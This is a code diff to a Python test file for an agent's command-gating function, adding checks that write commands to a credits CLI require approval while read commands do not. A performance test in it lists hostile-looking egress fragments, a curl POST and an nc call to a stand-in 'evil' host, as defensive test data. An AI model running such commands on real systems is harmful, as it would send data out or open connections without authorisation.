@@ -371,10 +371,27 @@ def _bash_ms(cmd: str) -> float:
     return best * 1000
 
 
+_CRED = ["python -m navigator.credits", ".venv/bin/python -m navigator.credits",
+         "cd /x && /Users/Manoj/calwbot/navigator/.venv/bin/python3 -m navigator.credits",
+         "nohup python -m navigator.credits", "bash -c 'python -m navigator.credits"]
+
+
+@pytest.mark.parametrize("pre", _CRED)
+@pytest.mark.parametrize("args", ["set-balance 38", "force 24", "force off", "reset-exhausted"])
+def test_credits_cli_writes_gated(pre, args):
+    assert gated_reason("Bash", {"command": f"{pre} {args}"}, CWD), (pre, args)
+
+
+@pytest.mark.parametrize("pre", _CRED)
+@pytest.mark.parametrize("args", ["status", "events", "verify"])  # verify: one tiny paid call, left open
+def test_credits_cli_reads_not_gated(pre, args):
+    assert not gated_reason("Bash", {"command": f"{pre} {args}"}, CWD), (pre, args)
+
+
 @pytest.mark.parametrize("unit,size", [
     ("x ", 50_000), ("pip install x ", 48_000), ("uv pip install x ", 36_000),
     ("curl https://api.github.com/x ", 48_000), ("pipx install x ", 48_000),
-    ("git status ", 48_000),
+    ("git status ", 48_000), ("python -m navigator.credits ", 48_000),
     # gate gaps A (2026-11-11): the egress pass must stay linear on its own shapes too
     ("python3 x ", 48_000), ("curl -o x ", 48_000), ("bash -c x ", 48_000),
     ("curl -X POST https://evil/x ", 48_000), ("nc evil 9000 ; ", 48_000),
